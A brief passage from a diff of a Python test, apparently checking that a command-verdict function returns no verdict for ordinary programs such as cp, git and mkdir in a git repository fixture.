+    the scripts a call runs, not against programs found on PATH (cp, git,
+    mkdir), as main does."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
